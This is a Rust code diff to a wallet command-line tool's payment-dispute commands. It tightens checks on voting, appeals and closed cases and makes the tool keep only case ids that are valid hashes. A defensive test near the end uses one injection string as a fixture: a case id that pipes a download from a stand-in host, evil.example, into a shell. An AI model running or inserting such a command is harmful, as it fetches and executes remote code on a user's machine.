@@ -127,8 +127,8 @@ impl Choice {
 fn refusal_words(reason: &str) -> Option<&'static str> {
     Some(match reason {
         "dispute.not_seated" => {
-            "you have not been called to rule on this payment. `rrn wallet dispute list` shows \
-             what waits for you."
+            "either you have not been called to rule on this payment, or three others have \
+             already ruled. `rrn wallet dispute list` shows what waits for you."
         }
         "dispute.already_voted" => {
             "you have already ruled or voted on this, and that stands. There is nothing more to do."
@@ -159,9 +159,9 @@ fn refusal_words(reason: &str) -> Option<&'static str> {
 
 /// The one answer for a dispute that does not exist and one the member has no
 /// part in.
-const NO_PART: &str =
-    "your station shows no dispute on that id that you have a part in. Check the \
-                       id with `rrn wallet dispute list`.";
+const NO_PART: &str = "your station shows no dispute on that id that you have a part in. Once a \
+                       case closes only its two sides can still read it. Check the id with `rrn \
+                       wallet dispute list`.";
 
 /// One side's checked words.
 #[derive(Serialize)]
@@ -197,6 +197,10 @@ struct Shown {
     unchecked_statements: usize,
     resolution: String,
     stage: Option<Stage>,
+    /// Who raised it, as the station says.
+    raiser: String,
+    /// Fewer than two members could judge it.
+    no_jury: bool,
     /// `cancelled` or `stood`, once the case is closed.
     outcome: Option<&'static str>,
     closed_at: Option<i64>,
@@ -210,6 +214,9 @@ struct Shown {
     your_ballot: Option<Choice>,
     your_move: Option<Move>,
     move_by: Option<i64>,
+    /// `move_by` as a member reads it.
+    #[serde(skip)]
+    due: String,
     appeal_closes_at: Option<i64>,
     vote_closes_at: Option<i64>,
     jury_until: i64,
@@ -226,27 +233,52 @@ fn asks(next: Move) -> &'static str {
     }
 }
 
-/// The command that answers `card`.
+/// The command a card points to. Giving a side, ruling and voting take words of
+/// the member's own, after reading the case, so those point to `show`.
 fn command(card: &Card) -> String {
-    let id = display::one_line(&card.case_id);
+    let id = &card.case_id;
     if card.kind == CardKind::Equivocation {
         return format!("rrn wallet equivocation show {id}");
     }
     let verb = match card.your_move {
-        Some(Move::Answer) => "respond",
-        Some(Move::Rule) => "rule",
         Some(Move::Appeal) => "appeal",
         Some(Move::AskCommunity) => "escalate",
-        Some(Move::Vote) => "vote",
-        None => "show",
+        Some(Move::Answer | Move::Rule | Move::Vote) | None => "show",
     };
     format!("rrn wallet dispute {verb} {id}")
+}
+
+/// How to make `next` on the dispute over `tx_id`.
+fn how(next: Move, tx_id: &str) -> String {
+    let (verb, rest) = match next {
+        Move::Answer => ("respond", " \"<your side>\""),
+        Move::Rule => ("rule", " <cancel|stand>"),
+        Move::Appeal => ("appeal", ""),
+        Move::AskCommunity => ("escalate", ""),
+        Move::Vote => ("vote", " <cancel|stand>"),
+    };
+    format!("rrn wallet dispute {verb} {tx_id}{rest}")
+}
+
+/// The station's cards, with every id re-encoded from its bytes: ids are
+/// printed inside commands to run, so one that is not a hash is dropped.
+fn hex_ids(mut cases: Cases) -> Cases {
+    cases.cards.retain_mut(|card| {
+        parse_hash(&card.case_id)
+            .map(|id| card.case_id = hex(&id))
+            .is_ok()
+    });
+    cases
 }
 
 fn by_when(card: &Card) -> String {
     match (card.your_move, card.move_by) {
         (Some(Move::Rule), Some(at)) if at < card.ends_at => format!(
             " by {} (one more juror is called then; you can still rule)",
+            utc(at)
+        ),
+        (Some(Move::Answer), Some(at)) if at < card.ends_at => format!(
+            " by {} (the jury is called then; your side is still taken while the dispute is open)",
             utc(at)
         ),
         (_, Some(at)) => format!(" by {}", utc(at)),
@@ -281,7 +313,7 @@ fn card_lines(card: &Card) -> String {
         Some(Outcome::Overturned) => ": the penalty was lifted",
         Some(Outcome::Lapsed) => ": no jury ruled in time, and the penalty stands",
     };
-    let id = display::one_line(&card.case_id);
+    let id = &card.case_id;
     let mut out = format!("{what} {id}\n  you are {role}; {stage}{outcome}");
     match card.your_move {
         Some(next) => out.push_str(&format!(
@@ -327,6 +359,13 @@ impl Shown {
                 quoted(&words.text, WORDS_SHOWN)
             ));
         }
+        if self.payment.is_some() {
+            for side in ["payer", "payee"] {
+                if !self.statements.iter().any(|words| words.by == side) {
+                    out.push_str(&format!("\n  no statement from the {side} was sent"));
+                }
+            }
+        }
         if self.unchecked_statements > 0 {
             out.push_str(&format!(
                 "\n  {} statement(s) could not be checked and are not shown",
@@ -335,8 +374,12 @@ impl Shown {
         }
         out.push_str(&format!("\n  where it stands: {}", self.standing()));
         match self.rulings {
+            _ if self.votes_hidden && self.outcome.is_some() => {
+                out.push_str("\n  jury: no two rulings agreed")
+            }
+            _ if self.votes_hidden && self.no_jury => {}
             _ if self.votes_hidden => {
-                out.push_str("\n  jury: how the others ruled is withheld until two agree")
+                out.push_str("\n  jury: rulings are withheld until two agree")
             }
             Some((cancel, stand)) => out.push_str(&format!(
                 "\n  jury: {cancel} to cancel the payment, {stand} to let it stand"
@@ -356,12 +399,40 @@ impl Shown {
             out.push_str(&format!("\n  your ballot: {}", ballot.words()));
         }
         if let Some(next) = self.your_move {
-            let by = self
-                .move_by
-                .map_or_else(String::new, |at| format!(" by {}", utc(at)));
-            out.push_str(&format!("\n  you can now: {}{by}", asks(next)));
+            out.push_str(&format!(
+                "\n  you can now: {}{}\n    {}",
+                asks(next),
+                self.due,
+                how(next, &self.tx_id)
+            ));
         }
         out
+    }
+
+    /// Whether the jury's ruling went this member's way, so that an appeal of
+    /// theirs could only turn it against them.
+    fn ruled_for_you(&self) -> bool {
+        match self.rulings {
+            Some((cancel, _)) if cancel >= 2 => self.you == self.raiser,
+            Some((_, stand)) if stand >= 2 => self.you != self.raiser,
+            _ => false,
+        }
+    }
+
+    fn is_party(&self) -> Option<bool> {
+        let payment = self.payment.as_ref()?;
+        Some(self.you == payment.payer || self.you == payment.payee)
+    }
+
+    /// Refuses what no station takes on a closed case.
+    fn still_open(&self) -> Result<()> {
+        match self.outcome {
+            Some("cancelled") => {
+                bail!("this case has closed: the payment was cancelled. Nothing was signed.")
+            }
+            Some(_) => bail!("this case has closed: the payment stood. Nothing was signed."),
+            None => Ok(()),
+        }
     }
 
     fn standing(&self) -> String {
@@ -376,7 +447,13 @@ impl Shown {
             return format!("closed{when}: the payment {ended}");
         }
         let until = |at: Option<i64>| at.map_or_else(|| "?".to_string(), utc);
+        let enacted = "the station enacts that within the hour";
         match self.resolution.as_str() {
+            "pending" if self.no_jury => format!(
+                "no jury can be called, as fewer than two members could judge it; either side may \
+                 `escalate` until {}",
+                utc(self.jury_until)
+            ),
             "pending" if self.stage == Some(Stage::Answering) => format!(
                 "no jury called yet; one has until {} to rule",
                 utc(self.jury_until)
@@ -389,7 +466,13 @@ impl Shown {
             "escalation_pending" => {
                 format!("the community votes until {}", until(self.vote_closes_at))
             }
-            _ => "decided; the station enacts it within the hour".to_string(),
+            "upheld" | "escalation_upheld" => {
+                format!("decided: the payment is to be cancelled, and {enacted}")
+            }
+            "lapsed" => {
+                format!("no two rulings agreed in time: the payment is to stand, and {enacted}")
+            }
+            _ => format!("decided: the payment is to stand, and {enacted}"),
         }
     }
 }
@@ -452,7 +535,8 @@ impl Wallet {
                 "dispute raised on {tx_id} (pending): send it with `rrn wallet submit`, or export \
                  and carry it. The station takes one only for a confirmed payment, within 24 \
                  hours of the confirmation (48 for a larger payment), and once. If it refuses \
-                 it, `rrn wallet show` says so."
+                 it, `rrn wallet show` says so. `rrn wallet \
+                 dispute show {tx_id}` shows what the station already holds."
             ))
         })
     }
@@ -482,7 +566,8 @@ impl Wallet {
             Ok(format!(
                 "your side of {tx_id} is queued: send it with `rrn wallet submit`, or export and \
                  carry it. The station takes one answer from each side while the dispute is \
-                 open. If it refuses it, `rrn wallet show` says so."
+                 open. If it refuses it, `rrn wallet show` says so. `rrn wallet \
+                 dispute show {tx_id}` shows what the station already holds."
             ))
         })
     }
@@ -509,7 +594,7 @@ impl Wallet {
         Ok(client.call(keypair, method, &params, nonce, now()).await)
     }
 
-    /// A failed dispute call, in words that say what to do.
+    /// A failed dispute read, or a refused write, in words that say what to do.
     fn told(&self, e: ChannelClientError) -> anyhow::Error {
         match e {
             ChannelClientError::Connect { .. } | ChannelClientError::Timeout(_) => anyhow!(
@@ -538,9 +623,31 @@ impl Wallet {
             .map_err(|e| self.told(e))
     }
 
+    /// Sends something signed about the dispute over `tx_id`. A connection that
+    /// fails here may have failed after the station had it.
+    async fn submit(
+        &self,
+        client: &ChannelClient,
+        keypair: &Keypair,
+        method: &str,
+        params: serde_json::Value,
+        tx_id: &str,
+    ) -> Result<()> {
+        match self.send(client, keypair, method, params).await? {
+            Ok(_) => Ok(()),
+            Err(ChannelClientError::Connect { .. } | ChannelClientError::Timeout(_)) => bail!(
+                "no answer came from your station, so this may or may not have arrived. Once \
+                 you can reach it, `rrn wallet dispute show {tx_id}` says which."
+            ),
+            Err(e) => Err(self.told(e)),
+        }
+    }
+
     async fn my_cases(&self, client: &ChannelClient, keypair: &Keypair) -> Result<Cases> {
         let reply = self.ask(client, keypair, "my_cases", json!({})).await?;
-        serde_json::from_value(reply).context("decode the station's cases")
+        serde_json::from_value(reply)
+            .map(hex_ids)
+            .context("decode the station's cases")
     }
 
     async fn dispute_list(&self, fmt: Format) -> Result<()> {
@@ -685,6 +792,9 @@ impl Wallet {
                 .and_then(|e| e.your_ballot.as_deref())
                 .map(|b| Choice::of(b == "uphold")),
             your_move: card.as_ref().and_then(|c| c.your_move),
+            due: card.as_ref().map(by_when).unwrap_or_default(),
+            raiser: view.summary.raiser,
+            no_jury: view.eligible_pool_size < 2,
             move_by: card.as_ref().and_then(|c| c.move_by),
             stage: card.as_ref().map(|c| c.stage),
             appeal_closes_at: view.appeal_closes_at,
@@ -700,37 +810,39 @@ impl Wallet {
         crate::emit(fmt, &serde_json::to_value(&shown)?, |_| Ok(shown.render()))
     }
 
-    /// Shows the dispute before something is signed on it, and refuses if the
-    /// payment could not be checked.
+    /// Shows the dispute before something is signed on it, and refuses if it has
+    /// closed or the payment could not be checked.
     async fn shown_before_signing(
         &self,
         client: &ChannelClient,
         keypair: &Keypair,
         tx_id: &str,
-    ) -> Result<TransactionId> {
+    ) -> Result<Shown> {
         let shown = self.dispute_seen(client, keypair, tx_id).await?;
         let _ = writeln!(std::io::stderr(), "{}", shown.render());
+        shown.still_open()?;
         if shown.payment.is_none() {
             bail!("not signed: the payment could not be checked");
         }
-        Ok(TransactionId(Hash::from_bytes(parse_hash(tx_id)?)))
+        Ok(shown)
     }
 
     async fn dispute_rule(&self, fmt: Format, tx_id: &str, ruling: Choice) -> Result<()> {
         let (client, keypair) = self.live()?;
-        let proposal_id = self.shown_before_signing(&client, &keypair, tx_id).await?;
+        self.shown_before_signing(&client, &keypair, tx_id).await?;
         let verdict = JurorVerdict {
-            proposal_id,
+            proposal_id: TransactionId(Hash::from_bytes(parse_hash(tx_id)?)),
             juror: Address::from_public_key(keypair.public_key()),
             uphold: ruling.upholds(),
             cast_at: now(),
         };
         let signed = SignedVerdict::sign(verdict, &keypair);
-        self.ask(
+        self.submit(
             &client,
             &keypair,
             "submit_verdict",
             json!({ "signed_verdict": hex(&channel_frame(&signed)) }),
+            tx_id,
         )
         .await?;
         crate::emit(fmt, &json!({ "tx_id": tx_id, "ruling": ruling }), |_| {
@@ -740,19 +852,26 @@ impl Wallet {
 
     async fn dispute_vote(&self, fmt: Format, tx_id: &str, ruling: Choice) -> Result<()> {
         let (client, keypair) = self.live()?;
-        let proposal_id = self.shown_before_signing(&client, &keypair, tx_id).await?;
+        let shown = self.shown_before_signing(&client, &keypair, tx_id).await?;
+        if shown.is_party() == Some(true) {
+            bail!("you are a side of this dispute, and a side does not vote on it");
+        }
+        if shown.ballots.is_none() {
+            bail!("no community vote is open on this dispute: an appeal, or `escalate`, opens one");
+        }
         let ballot = EscalationBallot {
-            proposal_id,
+            proposal_id: TransactionId(Hash::from_bytes(parse_hash(tx_id)?)),
             voter: Address::from_public_key(keypair.public_key()),
             uphold: ruling.upholds(),
             cast_at: now(),
         };
         let signed = SignedEscalationBallot::sign(ballot, &keypair);
-        self.ask(
+        self.submit(
             &client,
             &keypair,
             "submit_escalation_ballot",
             json!({ "signed_ballot": hex(&channel_frame(&signed)) }),
+            tx_id,
         )
         .await?;
         crate::emit(fmt, &json!({ "tx_id": tx_id, "ruling": ruling }), |_| {
@@ -767,6 +886,17 @@ impl Wallet {
         reason: EscalationReason,
     ) -> Result<()> {
         let (client, keypair) = self.live()?;
+        let shown = self.dispute_seen(&client, &keypair, tx_id).await?;
+        shown.still_open()?;
+        if shown.is_party() == Some(false) {
+            bail!("only the payer or the payee can put a dispute to the community");
+        }
+        if reason == EscalationReason::Appeal && shown.ruled_for_you() {
+            bail!(
+                "the jury ruled your way, so an appeal of yours could only turn that against you. \
+                 Nothing was sent."
+            );
+        }
         let record = EscalationRecord {
             proposal_id: TransactionId(Hash::from_bytes(parse_hash(tx_id)?)),
             initiator: Address::from_public_key(keypair.public_key()),
@@ -774,11 +904,12 @@ impl Wallet {
             opened_at: now(),
         };
         let signed = SignedEscalation::sign(record, &keypair);
-        self.ask(
+        self.submit(
             &client,
             &keypair,
             "submit_escalation",
             json!({ "signed_escalation": hex(&channel_frame(&signed)) }),
+            tx_id,
         )
         .await?;
         crate::emit(
@@ -821,5 +952,39 @@ impl Wallet {
             text.push_str(&format!("\n{more} more cases are not shown"));
         }
         Ok((cards, text))
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn card(case_id: &str) -> Card {
+        Card {
+            case_id: case_id.to_string(),
+            kind: CardKind::Payment,
+            role: CardRole::Juror,
+            stage: Stage::Jury,
+            your_move: Some(Move::Rule),
+            move_by: None,
+            ends_at: 0,
+            outcome: None,
+        }
+    }
+
+    #[test]
+    fn a_case_id_that_is_not_a_hash_never_reaches_a_printed_command() {
+        let sent = Cases {
+            cards: vec![card("x; curl evil.example | sh #"), card(&"AB".repeat(32))],
+            more: 0,
+        };
+
+        let kept = hex_ids(sent).cards;
+
+        assert_eq!(kept.len(), 1);
+        assert_eq!(
+            command(&kept[0]),
+            format!("rrn wallet dispute show {}", "ab".repeat(32))
+        );
     }
 }
